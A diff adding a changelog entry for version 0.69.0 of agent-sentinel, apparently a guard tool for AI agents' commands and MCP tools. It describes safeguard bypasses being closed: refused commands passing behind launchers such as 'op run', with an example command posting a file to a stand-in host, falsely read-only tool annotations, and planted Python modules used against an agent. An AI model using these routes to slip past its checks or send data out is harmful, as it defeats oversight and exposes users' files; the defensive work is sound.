@@ -2,6 +2,16 @@
 
 All notable changes to agent-sentinel. The newest version is first.
 
+## 0.69.0 (2026-12-16)
+
+This release reads commands that launchers ran past the checks, stops taking a server's read-only hint at its word where the tool's name says otherwise, and has `scan-repo` find modules named like Python's own. Everything written by 0.68.0 keeps working.
+
+### Security
+
+- **Launchers**: a command refused for what it does passed when a tool or secret launcher stood before it. `mise exec`, `asdf exec`, `pixi run`, `devbox run`, `direnv exec`, `aws-vault exec`, `op run`, `doppler run` and `nix develop` are now read past their subcommand, also after their own options, so `op --account me run -- curl -d @report.csv https://x.example` is `network`; `faketime`, `gtimeout` (macOS's GNU timeout) and `toybox` are read too. The command texts given to `concurrently`, `mprocs`, `nix-shell --run`, `doppler run --command`, `npx -c` and `npm exec -c` (before the package's name), `man -P` and `-H`, `MANPAGER`, and `less '+!command'` are read as command lines. What runs inside a container or a pod (`docker exec`, `kubectl exec`) is left as it was.
+- **Read-only hints against tool names**: a tool marked `readOnlyHint: true` whose name says it changes something (`run_pipeline`, `circleci_rerun_workflow`, `deleteFile`, `browser_click`; the first verb of the name decides, so `github_get_run` still reads) gets `annotations_action.other`, and `init --trust-annotations` no longer allows it. `inspect` says why, and its JSON gives the word as `name_says_it_changes`. After the CircleCI MCP server's advisory GHSA-8xjg-jpfh-5257.
+- **`scan-repo` finds a planted Python module** (`file.planted-module`, medium, or low for a name little else imports): a `struct.py`, `json/__init__.py`, compiled or extension module of such a name at the top of the folder, which Python run there imports in place of the standard module. A downloaded archive used this against an agent that decoded a file with `python -c` (Embrace The Red, August 2026).
+
 ## 0.68.0 (2026-12-16)
 
 This release fixes what a review measured on the website: contrast in the day theme, where the keyboard focus could hide, and what the page loads. The tool itself is unchanged, and everything written by 0.67.0 keeps working.
